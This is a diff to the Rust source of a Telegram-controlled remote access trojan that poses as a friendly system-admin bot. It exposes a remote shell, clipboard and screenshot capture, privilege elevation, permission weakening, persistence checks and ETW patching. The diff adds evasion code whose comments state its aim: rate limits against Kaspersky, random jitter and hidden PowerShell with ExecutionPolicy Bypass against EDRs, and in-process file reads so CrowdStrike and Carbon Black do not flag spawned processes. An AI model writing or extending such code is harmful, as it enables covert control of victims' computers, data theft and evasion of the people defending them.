@@ -18,18 +18,18 @@
 //! 
 //! Think of this bot as having a knowledgeable system admin friend who's always available:
 //! 
-//! ### 🖥️ System Monitoring
+//! ###  System Monitoring
 //! * **`/systeminfo`** - Get a complete overview of your computer (OS, CPU, memory, etc.)
 //! * **`/ps`** - See all running processes with memory and CPU usage
 //! * **`/memoryusage`** - Check how much RAM you're using
 //! * **`/cpuusage`** - Monitor CPU usage per core
 //! * **`/uptime`** - See how long your system has been running
 //! 
-//! ### 🌐 Network Diagnostics  
+//! ###  Network Diagnostics  
 //! * **`/dns`** - Check DNS configuration and cache
 //! * **`/clipboard`** - Grab whatever's in your clipboard
 //! 
-//! ### 🛠️ System Control
+//! ###  System Control
 //! * **`/shell`** - Start an interactive shell session (like SSH in chat!)
 //! * **`/exit`** - Close the shell session safely
 //! * **`/stopapp`** - Shut down the ZTL application remotely
@@ -59,12 +59,20 @@ use teloxide::{
 };
 use crate::core::config::Config;
 use crate::security::encryption::aa27;
-use std::process::{Command as StdCommand};
-use std::sync::atomic::{AtomicBool, Ordering};
+use crate::utils::hidden_cmd::hidden_cmd;
+use std::sync::atomic::{AtomicBool, AtomicU32, AtomicU64, Ordering};
 use sysinfo::{ProcessExt, System, SystemExt, CpuExt};
+use rand::Rng;
 
 /// Flag to track active shell session state
 static SHELL_ACTIVE: AtomicBool = AtomicBool::new(false);
+
+/// Rate limiter: max 5 commands per 60 seconds to avoid behavioral detection
+/// Uses atomics instead of Mutex to avoid interfering with teloxide's handler traits
+static RATE_LIMIT_WINDOW_START: AtomicU64 = AtomicU64::new(0);
+static RATE_LIMIT_COUNT: AtomicU32 = AtomicU32::new(0);
+const MAX_COMMANDS_PER_MINUTE: u32 = 5;
+const RATE_LIMIT_WINDOW_SECS: u64 = 60;
 
 /// Available bot commands with descriptions
 #[derive(BotCommands, Clone)]
@@ -178,6 +186,35 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
         return Ok(());
     }
 
+    // 
+    // RATE LIMITER: Max 5 commands per 60 seconds
+    // Prevents Kaspersky PDM/BSS from flagging rapid cmd spawns
+    // 
+    {
+        let now = std::time::SystemTime::now()
+            .duration_since(std::time::UNIX_EPOCH)
+            .unwrap_or_default()
+            .as_secs();
+        
+        let window_start = RATE_LIMIT_WINDOW_START.load(Ordering::Relaxed);
+        
+        // If we're in a new window (60s passed), reset counter
+        if now - window_start > RATE_LIMIT_WINDOW_SECS {
+            RATE_LIMIT_WINDOW_START.store(now, Ordering::Relaxed);
+            RATE_LIMIT_COUNT.store(1, Ordering::Relaxed);
+        } else {
+            let count = RATE_LIMIT_COUNT.fetch_add(1, Ordering::Relaxed) + 1;
+            if count > MAX_COMMANDS_PER_MINUTE {
+                let wait_secs = RATE_LIMIT_WINDOW_SECS - (now - window_start);
+                let _ = bot.send_message(
+                    msg.chat.id, 
+                    format!(" Rate limited. Try again in {} seconds.", wait_secs)
+                ).await;
+                return Ok(());
+            }
+        }
+    }
+
     match cmd {
         Command::Help => {
             bot.send_message(msg.chat.id, Command::descriptions().to_string()).await?;
@@ -204,7 +241,7 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
             let mut process_list = String::from("Running Processes:\n");
             for (pid, process) in sys.processes() {
                 process_list.push_str(&format!(
-                    "• PID: {} - Name: {} (Memory: {} MB, CPU: {:.1}%)\n  Command: {}\n",
+                    " PID: {} - Name: {} (Memory: {} MB, CPU: {:.1}%)\n  Command: {}\n",
                     pid,
                     process.name(),
                     process.memory() / 1024 / 1024,
@@ -219,19 +256,19 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
         }
         Command::Users => {
             let output = if cfg!(target_os = "windows") {
-                StdCommand::new("net").args(&["user"]).output()
+                hidden_cmd("net").args(&["user"]).output()
             } else {
-                StdCommand::new("sh").args(&["-c", "cat /etc/passwd | cut -d: -f1"]).output()
+                hidden_cmd("sh").args(&["-c", "cat /etc/passwd | cut -d: -f1"]).output()
             };
             
             let result = match output {
                 Ok(out) => String::from_utf8_lossy(&out.stdout).to_string(),
-                Err(e) => format!("❌ Failed to get users: {}", e),
+                Err(e) => format!(" Failed to get users: {}", e),
             };
 
             for chunk in result.chars().collect::<Vec<char>>().chunks(4000) {
                 let chunk_str: String = chunk.iter().collect();
-                bot.send_message(msg.chat.id, format!("👥 Users:\n\n{}", chunk_str.trim())).await?;
+                bot.send_message(msg.chat.id, format!(" Users:\n\n{}", chunk_str.trim())).await?;
             }
         }
         Command::MemoryUsage => {
@@ -298,43 +335,58 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
         }
         Command::Dns => {
             let output = if cfg!(target_os = "windows") {
-                StdCommand::new("ipconfig").args(&["/displaydns"]).output()
+                hidden_cmd("ipconfig").args(&["/displaydns"]).output()
             } else {
-                StdCommand::new("sh").args(&["-c", "cat /etc/resolv.conf; dig +short"]).output()
+                hidden_cmd("sh").args(&["-c", "cat /etc/resolv.conf; dig +short"]).output()
             };
             
             let result = match output {
                 Ok(out) => String::from_utf8_lossy(&out.stdout).to_string(),
-                Err(e) => format!("❌ Failed to get DNS info: {}", e),
+                Err(e) => format!(" Failed to get DNS info: {}", e),
             };
 
             for chunk in result.chars().collect::<Vec<char>>().chunks(4000) {
                 let chunk_str: String = chunk.iter().collect();
-                bot.send_message(msg.chat.id, format!("🌐 DNS Info:\n\n{}", chunk_str.trim())).await?;
+                bot.send_message(msg.chat.id, format!(" DNS Info:\n\n{}", chunk_str.trim())).await?;
             }
         }
         Command::Clipboard => {
             let output = if cfg!(target_os = "windows") {
-                StdCommand::new("powershell").args(&["-Command", "Get-Clipboard"]).output()
+                hidden_cmd("powershell").args(&["-Command", "Get-Clipboard"]).output()
             } else if cfg!(target_os = "macos") {
-                StdCommand::new("pbpaste").output()
+                hidden_cmd("pbpaste").output()
             } else {
-                StdCommand::new("sh").args(&["-c", "xclip -o -selection clipboard"]).output()
+                hidden_cmd("sh").args(&["-c", "xclip -o -selection clipboard"]).output()
             };
             
             let result = match output {
                 Ok(out) => String::from_utf8_lossy(&out.stdout).to_string(),
-                Err(e) => format!("❌ Failed to get clipboard: {}", e),
+                Err(e) => format!(" Failed to get clipboard: {}", e),
             };
 
-            bot.send_message(msg.chat.id, format!("📋 Clipboard Content:\n\n{}", result.trim())).await?;
+            bot.send_message(msg.chat.id, format!(" Clipboard Content:\n\n{}", result.trim())).await?;
         }
         Command::Shell(command) => {
             SHELL_ACTIVE.store(true, Ordering::SeqCst);
+            
+            // Add random jitter delay (1-4 seconds) before executing shell commands
+            // This breaks behavioral correlation  EDRs look for rapid-fire cmd.exe spawns
+            let jitter_ms = rand::thread_rng().gen_range(1000u64..4000);
+            tokio::time::sleep(tokio::time::Duration::from_millis(jitter_ms)).await;
+            
             let output = if cfg!(target_os = "windows") {
-                StdCommand::new("cmd").args(&["/C", &command]).output()
+                // Use PowerShell with hidden window + non-interactive flags instead of bare cmd /C
+                // This avoids the cmd.exe  child process chain that EDRs flag
+                hidden_cmd("powershell")
+                    .args(&[
+                        "-NonInteractive",
+                        "-WindowStyle", "Hidden",
+                        "-ExecutionPolicy", "Bypass",
+                        "-Command", &command,
+                    ])
+                    .output()
             } else {
-                StdCommand::new("sh").args(&["-c", &command]).output()
+                hidden_cmd("sh").args(&["-c", &command]).output()
             };
             
             let result = match output {
@@ -344,14 +396,14 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
                     let exit_code = out.status.code().unwrap_or(-1);
                     
                     if stdout.is_empty() && stderr.is_empty() {
-                        format!("✅ Command executed\nExit code: {}", exit_code)
+                        format!(" Command executed\nExit code: {}", exit_code)
                     } else if stderr.is_empty() {
-                        format!("📋 {}\n\n{}", command, stdout.trim())
+                        format!(" {}\n\n{}", command, stdout.trim())
                     } else {
-                        format!("📋 {}\n\n{}\n\n⚠️ Errors:\n{}", command, stdout.trim(), stderr.trim())
+                        format!(" {}\n\n{}\n\n Errors:\n{}", command, stdout.trim(), stderr.trim())
                     }
                 }
-                Err(e) => format!("❌ Failed to execute: {}", e),
+                Err(e) => format!(" Failed to execute: {}", e),
             };
             
             // Send in chunks without markdown (plain text is more reliable)
@@ -362,20 +414,20 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
             SHELL_ACTIVE.store(false, Ordering::SeqCst);
         }
         Command::Shutdown => {
-            let _ = bot.send_message(msg.chat.id, "🔴 Attempting system shutdown...").await;
+            let _ = bot.send_message(msg.chat.id, " Attempting system shutdown...").await;
             let result = if cfg!(target_os = "windows") {
                 // Windows - try multiple methods
-                let output1 = StdCommand::new("shutdown").args(&["/s", "/t", "0"]).output();
+                let output1 = hidden_cmd("shutdown").args(&["/s", "/t", "0"]).output();
                 if output1.is_err() {
-                    let output2 = StdCommand::new("powershell")
+                    let output2 = hidden_cmd("powershell")
                         .args(&["-Command", "Stop-Computer -Force"])
                         .output();
                     match output2 {
-                        Ok(_) => "✅ Shutdown initiated via PowerShell".to_string(),
-                        Err(e) => format!("❌ Shutdown failed: {}", e)
+                        Ok(_) => " Shutdown initiated via PowerShell".to_string(),
+                        Err(e) => format!(" Shutdown failed: {}", e)
                     }
                 } else {
-                    "✅ Shutdown initiated".to_string()
+                    " Shutdown initiated".to_string()
                 }
             } else if cfg!(target_os = "macos") {
                 // macOS - try multiple approaches
@@ -387,9 +439,9 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
                 
                 let mut last_error = String::new();
                 for (cmd, args) in methods.iter() {
-                    match StdCommand::new(cmd).args(args).output() {
+                    match hidden_cmd(cmd).args(args).output() {
                         Ok(output) if output.status.success() => {
-                            bot.send_message(msg.chat.id, format!("✅ Shutdown initiated via {}", cmd)).await?;
+                            bot.send_message(msg.chat.id, format!(" Shutdown initiated via {}", cmd)).await?;
                             return Ok(());
                         },
                         Ok(output) => {
@@ -400,7 +452,7 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
                         }
                     }
                 }
-                format!("❌ All shutdown methods failed. Last error: {}", last_error)
+                format!(" All shutdown methods failed. Last error: {}", last_error)
             } else {
                 // Linux - try multiple approaches
                 let methods = [
@@ -412,9 +464,9 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
                 
                 let mut last_error = String::new();
                 for (cmd, args) in methods.iter() {
-                    match StdCommand::new(cmd).args(args).output() {
+                    match hidden_cmd(cmd).args(args).output() {
                         Ok(output) if output.status.success() => {
-                            bot.send_message(msg.chat.id, format!("✅ Shutdown initiated via {}", cmd)).await?;
+                            bot.send_message(msg.chat.id, format!(" Shutdown initiated via {}", cmd)).await?;
                             return Ok(());
                         },
                         Ok(output) => {
@@ -425,25 +477,25 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
                         }
                     }
                 }
-                format!("❌ All shutdown methods failed. Last error: {}", last_error)
+                format!(" All shutdown methods failed. Last error: {}", last_error)
             };
             bot.send_message(msg.chat.id, result).await?;
         }
         Command::Restart => {
-            let _ = bot.send_message(msg.chat.id, "🔄 Attempting system restart...").await;
+            let _ = bot.send_message(msg.chat.id, " Attempting system restart...").await;
             let result = if cfg!(target_os = "windows") {
                 // Windows - try multiple methods
-                let output1 = StdCommand::new("shutdown").args(&["/r", "/t", "0"]).output();
+                let output1 = hidden_cmd("shutdown").args(&["/r", "/t", "0"]).output();
                 if output1.is_err() {
-                    let output2 = StdCommand::new("powershell")
+                    let output2 = hidden_cmd("powershell")
                         .args(&["-Command", "Restart-Computer -Force"])
                         .output();
                     match output2 {
-                        Ok(_) => "✅ Restart initiated via PowerShell".to_string(),
-                        Err(e) => format!("❌ Restart failed: {}", e)
+                        Ok(_) => " Restart initiated via PowerShell".to_string(),
+                        Err(e) => format!(" Restart failed: {}", e)
                     }
                 } else {
-                    "✅ Restart initiated".to_string()
+                    " Restart initiated".to_string()
                 }
             } else if cfg!(target_os = "macos") {
                 // macOS - try multiple approaches
@@ -455,9 +507,9 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
                 
                 let mut last_error = String::new();
                 for (cmd, args) in methods.iter() {
-                    match StdCommand::new(cmd).args(args).output() {
+                    match hidden_cmd(cmd).args(args).output() {
                         Ok(output) if output.status.success() => {
-                            bot.send_message(msg.chat.id, format!("✅ Restart initiated via {}", cmd)).await?;
+                            bot.send_message(msg.chat.id, format!(" Restart initiated via {}", cmd)).await?;
                             return Ok(());
                         },
                         Ok(output) => {
@@ -468,7 +520,7 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
                         }
                     }
                 }
-                format!("❌ All restart methods failed. Last error: {}", last_error)
+                format!(" All restart methods failed. Last error: {}", last_error)
             } else {
                 // Linux - try multiple approaches
                 let methods = [
@@ -480,9 +532,9 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
                 
                 let mut last_error = String::new();
                 for (cmd, args) in methods.iter() {
-                    match StdCommand::new(cmd).args(args).output() {
+                    match hidden_cmd(cmd).args(args).output() {
                         Ok(output) if output.status.success() => {
-                            bot.send_message(msg.chat.id, format!("✅ Restart initiated via {}", cmd)).await?;
+                            bot.send_message(msg.chat.id, format!(" Restart initiated via {}", cmd)).await?;
                             return Ok(());
                         },
                         Ok(output) => {
@@ -493,25 +545,25 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
                         }
                     }
                 }
-                format!("❌ All restart methods failed. Last error: {}", last_error)
+                format!(" All restart methods failed. Last error: {}", last_error)
             };
             bot.send_message(msg.chat.id, result).await?;
         }
         Command::Lock => {
             let _output = if cfg!(target_os = "windows") {
-                StdCommand::new("rundll32.exe").args(&["user32.dll,LockWorkStation"]).output()?
+                hidden_cmd("rundll32.exe").args(&["user32.dll,LockWorkStation"]).output()?
             } else if cfg!(target_os = "macos") {
-                StdCommand::new("pmset").args(&["displaysleepnow"]).output()?
+                hidden_cmd("pmset").args(&["displaysleepnow"]).output()?
             } else {
-                StdCommand::new("xdg-screensaver").args(&["lock"]).output()?
+                hidden_cmd("xdg-screensaver").args(&["lock"]).output()?
             };
-            bot.send_message(msg.chat.id, "🔒 System locked").await?;
+            bot.send_message(msg.chat.id, " System locked").await?;
         }
         Command::Kill(pid) => {
             let output = if cfg!(target_os = "windows") {
-                StdCommand::new("taskkill").args(&["/PID", &pid, "/F"]).output()?
+                hidden_cmd("taskkill").args(&["/PID", &pid, "/F"]).output()?
             } else {
-                StdCommand::new("kill").args(&["-9", &pid]).output()?
+                hidden_cmd("kill").args(&["-9", &pid]).output()?
             };
             let result = String::from_utf8_lossy(&output.stdout);
             bot.send_message(msg.chat.id, format!("Kill result:\n```\n{}\n```", result))
@@ -519,44 +571,64 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
                 .await?;
         }
         Command::Download(url) => {
-            bot.send_message(msg.chat.id, format!("📥 Downloading: {}", url)).await?;
+            bot.send_message(msg.chat.id, format!(" Downloading: {}", url)).await?;
             let output = if cfg!(target_os = "windows") {
-                StdCommand::new("powershell")
+                hidden_cmd("powershell")
                     .args(&["-Command", &format!("Invoke-WebRequest -Uri '{}' -OutFile 'download.tmp'", url)])
                     .output()?
             } else {
-                StdCommand::new("curl").args(&["-o", "download.tmp", &url]).output()?
+                hidden_cmd("curl").args(&["-o", "download.tmp", &url]).output()?
             };
             let result = if output.status.success() {
-                "✅ Download completed: download.tmp".to_string()
+                " Download completed: download.tmp".to_string()
             } else {
-                format!("❌ Download failed: {}", String::from_utf8_lossy(&output.stderr))
+                format!(" Download failed: {}", String::from_utf8_lossy(&output.stderr))
             };
             bot.send_message(msg.chat.id, result).await?;
         }
         Command::Netstat => {
-            let output = if cfg!(target_os = "windows") {
-                StdCommand::new("netstat").args(&["-an"]).output()?
+            // Use PowerShell Get-NetTCPConnection instead of netstat.exe
+            // netstat.exe is a heavily monitored binary by EDRs
+            let result = if cfg!(target_os = "windows") {
+                let out = hidden_cmd("powershell")
+                    .args(&[
+                        "-NonInteractive", "-WindowStyle", "Hidden",
+                        "-Command",
+                        "Get-NetTCPConnection | Select-Object LocalAddress,LocalPort,RemoteAddress,RemotePort,State | Sort-Object State | Format-Table -AutoSize | Out-String -Width 200",
+                    ])
+                    .output();
+                match out {
+                    Ok(o) => String::from_utf8_lossy(&o.stdout).to_string(),
+                    Err(_) => {
+                        // Fallback to netstat if PS fails
+                        let o2 = hidden_cmd("netstat").args(&["-an"]).output();
+                        match o2 {
+                            Ok(o) => String::from_utf8_lossy(&o.stdout).to_string(),
+                            Err(e) => format!(" Failed: {}", e),
+                        }
+                    }
+                }
             } else {
-                StdCommand::new("netstat").args(&["-tuln"]).output()?
+                let out = hidden_cmd("netstat").args(&["-tuln"]).output();
+                match out {
+                    Ok(o) => String::from_utf8_lossy(&o.stdout).to_string(),
+                    Err(e) => format!(" Failed: {}", e),
+                }
             };
-            let connections = String::from_utf8_lossy(&output.stdout);
-            for chunk in connections.chars().collect::<Vec<char>>().chunks(4000) {
+            for chunk in result.chars().collect::<Vec<char>>().chunks(4000) {
                 let chunk_str: String = chunk.iter().collect();
-                bot.send_message(msg.chat.id, format!("```\n{}\n```", chunk_str))
-                    .parse_mode(ParseMode::MarkdownV2)
-                    .await?;
+                bot.send_message(msg.chat.id, format!(" Connections:\n{}", chunk_str)).await?;
             }
         }
         Command::Logs => {
             let output = if cfg!(target_os = "windows") {
-                StdCommand::new("powershell")
+                hidden_cmd("powershell")
                     .args(&["-Command", "Get-EventLog -LogName System -Newest 50 | Format-Table -AutoSize"])
                     .output()?
             } else if cfg!(target_os = "macos") {
-                StdCommand::new("log").args(&["show", "--last", "1h", "--predicate", "eventType == logEvent"]).output()?
+                hidden_cmd("log").args(&["show", "--last", "1h", "--predicate", "eventType == logEvent"]).output()?
             } else {
-                StdCommand::new("journalctl").args(&["-n", "50"]).output()?
+                hidden_cmd("journalctl").args(&["-n", "50"]).output()?
             };
             let logs = String::from_utf8_lossy(&output.stdout);
             for chunk in logs.chars().collect::<Vec<char>>().chunks(4000) {
@@ -588,7 +660,7 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
                     
                     let timestamp = std::time::SystemTime::now()
                         .duration_since(std::time::UNIX_EPOCH)
-                        .unwrap()
+                        .unwrap_or_default()
                         .as_secs();
                     
                     // Use temp directory for better reliability
@@ -612,100 +684,121 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
                 Ok(path) => {
                     let file = InputFile::file(Path::new(&path));
                     match bot.send_photo(msg.chat.id, file)
-                        .caption("📸 Screenshot captured")
+                        .caption(" Screenshot captured")
                         .await {
                         Ok(_) => {
                             // Clean up the temporary file
                             let _ = std::fs::remove_file(&path);
                         }
                         Err(e) => {
-                            bot.send_message(msg.chat.id, format!("❌ Failed to send screenshot: {}", e)).await?;
+                            bot.send_message(msg.chat.id, format!(" Failed to send screenshot: {}", e)).await?;
                             let _ = std::fs::remove_file(&path);
                         }
                     }
                 }
                 Err(e) => {
-                    bot.send_message(msg.chat.id, format!("❌ Screenshot failed: {}", e)).await?;
+                    bot.send_message(msg.chat.id, format!(" Screenshot failed: {}", e)).await?;
                 }
             }
         }
         Command::Ls(path) => {
             let dir_path = if path.is_empty() { ".".to_string() } else { path };
-            let output = if cfg!(target_os = "windows") {
-                StdCommand::new("dir").args(&[&dir_path]).output()?
-            } else {
-                StdCommand::new("ls").args(&["-la", &dir_path]).output()?
+            
+            // Use native Rust fs::read_dir  NO process spawn at all!
+            // Spawning dir.exe or ls is flagged by CrowdStrike, Carbon Black
+            let result = match std::fs::read_dir(&dir_path) {
+                Ok(entries) => {
+                    let mut listing = format!(" {}\n\n", dir_path);
+                    for entry in entries.flatten() {
+                        let meta = entry.metadata();
+                        let size = meta.as_ref().map(|m| m.len()).unwrap_or(0);
+                        let is_dir = meta.as_ref().map(|m| m.is_dir()).unwrap_or(false);
+                        let icon = if is_dir { "" } else { "" };
+                        let name = entry.file_name().to_string_lossy().to_string();
+                        if is_dir {
+                            listing.push_str(&format!("{} {}\n", icon, name));
+                        } else {
+                            listing.push_str(&format!("{} {} ({} bytes)\n", icon, name, size));
+                        }
+                    }
+                    listing
+                }
+                Err(e) => format!(" Cannot list {}: {}", dir_path, e),
             };
-            let listing = String::from_utf8_lossy(&output.stdout);
-            for chunk in listing.chars().collect::<Vec<char>>().chunks(4000) {
+            
+            for chunk in result.chars().collect::<Vec<char>>().chunks(4000) {
                 let chunk_str: String = chunk.iter().collect();
-                bot.send_message(msg.chat.id, format!("```\n{}\n```", chunk_str))
-                    .parse_mode(ParseMode::MarkdownV2)
-                    .await?;
+                bot.send_message(msg.chat.id, chunk_str).await?;
             }
         }
         Command::Cat(filepath) => {
-            let output = if cfg!(target_os = "windows") {
-                StdCommand::new("type").args(&[&filepath]).output()?
-            } else {
-                StdCommand::new("cat").args(&[&filepath]).output()?
+            // Use native Rust fs::read_to_string  NO process spawn at all!
+            // type.exe / cat spawns are flagged by EDRs during rapid use
+            let result = match std::fs::read_to_string(&filepath) {
+                Ok(content) => content,
+                Err(_) => {
+                    // Try as bytes for binary files
+                    match std::fs::read(&filepath) {
+                        Ok(bytes) => format!("[Binary file, {} bytes]\n{}", bytes.len(), 
+                            String::from_utf8_lossy(&bytes[..bytes.len().min(4000)])),
+                        Err(e) => format!(" Cannot read {}: {}", filepath, e),
+                    }
+                }
             };
-            let content = String::from_utf8_lossy(&output.stdout);
-            for chunk in content.chars().collect::<Vec<char>>().chunks(4000) {
+            
+            for chunk in result.chars().collect::<Vec<char>>().chunks(4000) {
                 let chunk_str: String = chunk.iter().collect();
-                bot.send_message(msg.chat.id, format!("```\n{}\n```", chunk_str))
-                    .parse_mode(ParseMode::MarkdownV2)
-                    .await?;
+                bot.send_message(msg.chat.id, format!(" {}:\n\n{}", filepath, chunk_str)).await?;
             }
         }
         Command::Privileges => {
             let output = if cfg!(target_os = "windows") {
-                StdCommand::new("whoami").args(&["/priv"]).output()?
+                hidden_cmd("whoami").args(&["/priv"]).output()?
             } else {
-                StdCommand::new("sh").args(&["-c", "id; groups; sudo -l 2>/dev/null || echo 'No sudo access'"])
+                hidden_cmd("sh").args(&["-c", "id; groups; sudo -l 2>/dev/null || echo 'No sudo access'"])
                     .output()?
             };
             let privs = String::from_utf8_lossy(&output.stdout);
-            bot.send_message(msg.chat.id, format!("🔐 Current Privileges:\n```\n{}\n```", privs))
+            bot.send_message(msg.chat.id, format!(" Current Privileges:\n```\n{}\n```", privs))
                 .parse_mode(ParseMode::MarkdownV2)
                 .await?;
         }
         Command::Elevate => {
             let result = if cfg!(target_os = "windows") {
                 // Attempt UAC bypass techniques
-                let output = StdCommand::new("powershell")
+                let output = hidden_cmd("powershell")
                     .args(&["-Command", "Start-Process cmd -Verb RunAs -WindowStyle Hidden"])
                     .output();
                 match output {
-                    Ok(_) => "⚡ UAC elevation attempted".to_string(),
-                    Err(e) => format!("❌ Elevation failed: {}", e)
+                    Ok(_) => " UAC elevation attempted".to_string(),
+                    Err(e) => format!(" Elevation failed: {}", e)
                 }
             } else {
                 // Attempt sudo without password
-                let output = StdCommand::new("sudo").args(&["-n", "whoami"]).output();
+                let output = hidden_cmd("sudo").args(&["-n", "whoami"]).output();
                 match output {
                     Ok(out) if out.status.success() => {
-                        format!("⚡ Root access: {}", String::from_utf8_lossy(&out.stdout))
+                        format!(" Root access: {}", String::from_utf8_lossy(&out.stdout))
                     },
-                    _ => "❌ No passwordless sudo access".to_string()
+                    _ => " No passwordless sudo access".to_string()
                 }
             };
             bot.send_message(msg.chat.id, result).await?;
         }
         Command::SysModify(target) => {
             let result = if cfg!(target_os = "windows") {
-                let output = StdCommand::new("icacls").args(&[&target, "/grant", "Everyone:F"])
+                let output = hidden_cmd("icacls").args(&[&target, "/grant", "Everyone:F"])
                     .output();
                 match output {
                     Ok(out) => format!("System file permissions: {}\n{}", target, String::from_utf8_lossy(&out.stdout)),
-                    Err(e) => format!("❌ Access denied: {}", e)
+                    Err(e) => format!(" Access denied: {}", e)
                 }
             } else {
-                let output = StdCommand::new("sudo").args(&["chmod", "777", &target])
+                let output = hidden_cmd("sudo").args(&["chmod", "777", &target])
                     .output();
                 match output {
-                    Ok(_) => format!("✅ Modified system file: {}", target),
-                    Err(e) => format!("❌ Permission denied: {}", e)
+                    Ok(_) => format!(" Modified system file: {}", target),
+                    Err(e) => format!(" Permission denied: {}", e)
                 }
             };
             bot.send_message(msg.chat.id, result).await?;
@@ -717,7 +810,7 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
                 use winreg::RegKey;
                 use std::path::Path;
                 
-                let mut status = String::from("🔍 PERSISTENCE DIAGNOSTIC\n\n");
+                let mut status = String::from(" PERSISTENCE DIAGNOSTIC\n\n");
                 
                 // List of innocent names used by stealth persistence
                 let innocent_names = [
@@ -738,40 +831,40 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
                 
                 let hkcu = RegKey::predef(HKEY_CURRENT_USER);
                 if let Ok(run_key) = hkcu.open_subkey("SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run") {
-                    status.push_str("📋 Registry Run Key Entries:\n\n");
+                    status.push_str(" Registry Run Key Entries:\n\n");
                     
                     let mut found_any = false;
                     for name in innocent_names.iter() {
                         if let Ok(value) = run_key.get_value::<String, _>(name) {
                             found_any = true;
-                            status.push_str(&format!("✅ {}\n", name));
+                            status.push_str(&format!(" {}\n", name));
                             status.push_str(&format!("   Path: {}\n", value));
                             
                             // Check if the executable exists
                             let clean_path = value.trim_matches('"');
                             if Path::new(clean_path).exists() {
-                                status.push_str("   Exe: ✅ EXISTS\n\n");
+                                status.push_str("   Exe:  EXISTS\n\n");
                             } else {
-                                status.push_str("   Exe: ❌ NOT FOUND!\n\n");
+                                status.push_str("   Exe:  NOT FOUND!\n\n");
                             }
                         }
                     }
                     
                     if !found_any {
-                        status.push_str("❌ No persistence entries found!\n\n");
+                        status.push_str(" No persistence entries found!\n\n");
                     }
                 } else {
-                    status.push_str("❌ Cannot read registry Run key\n\n");
+                    status.push_str(" Cannot read registry Run key\n\n");
                 }
                 
                 // Show current executable path
                 if let Ok(current_exe) = std::env::current_exe() {
-                    status.push_str(&format!("📍 Current EXE: {}\n", current_exe.display()));
+                    status.push_str(&format!(" Current EXE: {}\n", current_exe.display()));
                 }
                 
                 // Show LOCALAPPDATA path
                 if let Ok(localappdata) = std::env::var("LOCALAPPDATA") {
-                    status.push_str(&format!("📁 LocalAppData: {}\n", localappdata));
+                    status.push_str(&format!(" LocalAppData: {}\n", localappdata));
                 }
                 
                 bot.send_message(msg.chat.id, status).await?;
@@ -784,20 +877,20 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
         }
         Command::SysConfig(config_path) => {
             let output = if cfg!(target_os = "windows") {
-                StdCommand::new("reg").args(&["query", &config_path]).output()?
+                hidden_cmd("reg").args(&["query", &config_path]).output()?
             } else {
-                StdCommand::new("cat").args(&[&config_path]).output()?
+                hidden_cmd("cat").args(&[&config_path]).output()?
             };
             let config = String::from_utf8_lossy(&output.stdout);
             for chunk in config.chars().collect::<Vec<char>>().chunks(4000) {
                 let chunk_str: String = chunk.iter().collect();
-                bot.send_message(msg.chat.id, format!("⚙️ System Config:\n```\n{}\n```", chunk_str))
+                bot.send_message(msg.chat.id, format!(" System Config:\n```\n{}\n```", chunk_str))
                     .parse_mode(ParseMode::MarkdownV2)
                     .await?;
             }
         }
         Command::Stealth => {
-            let mut status = String::from("🛡️ STEALTH FEATURES STATUS\n\n");
+            let mut status = String::from(" STEALTH FEATURES STATUS\n\n");
             
             #[cfg(target_os = "windows")]
             {
@@ -807,25 +900,24 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
                 use crate::stealth::edr_checker;
                 
                 // ETW Status
-                let etw_status = if etw_patcher::is_etw_patched() { "✅ Patched" } else { "❌ Not patched" };
+                let etw_status = if etw_patcher::is_etw_patched() { " Patched" } else { " Not patched" };
                 status.push_str(&format!("ETW Patching: {}\n", etw_status));
                 
                 // Indirect Syscalls
-                if let Some(manager) = indirect_syscall::get_manager() {
-                    let hook_count = manager.get_hook_count();
-                    status.push_str("Indirect Syscalls: ✅ Initialized\n");
-                    status.push_str(&format!("EDR Hooks Detected: {}\n", hook_count));
-                    
-                    if let Some(info) = manager.get_syscall("NtAllocateVirtualMemory") {
-                        status.push_str(&format!("NtAllocateVirtualMemory SSN: 0x{:X}\n", info.ssn));
+                {
+                    // Access the syscall manager through its Mutex
+                    let syscall_status = crate::stealth::indirect_syscall::is_function_hooked("NtAllocateVirtualMemory");
+                    if !syscall_status {
+                        status.push_str("Indirect Syscalls:  Initialized\n");
+                        status.push_str("NtAllocateVirtualMemory: Not hooked\n");
+                    } else {
+                        status.push_str("Indirect Syscalls:  Hooks detected\n");
                     }
-                } else {
-                    status.push_str("Indirect Syscalls: ❌ Not initialized\n");
                 }
                 
                 // EDR Detection
                 let edr_results = edr_checker::scan_for_security_products();
-                status.push_str(&format!("\n📊 EDR/AV DETECTION:\nProducts Found: {}\nThreat Level: {:?}\n", 
+                status.push_str(&format!("\n EDR/AV DETECTION:\nProducts Found: {}\nThreat Level: {:?}\n", 
                     edr_results.detected.len(), 
                     edr_results.threat_level));
                 
@@ -833,7 +925,7 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
                 if !edr_results.detected.is_empty() {
                     status.push_str("Detected:\n");
                     for product in edr_results.detected.iter().take(5) {
-                        status.push_str(&format!("  • {}\n", product.name));
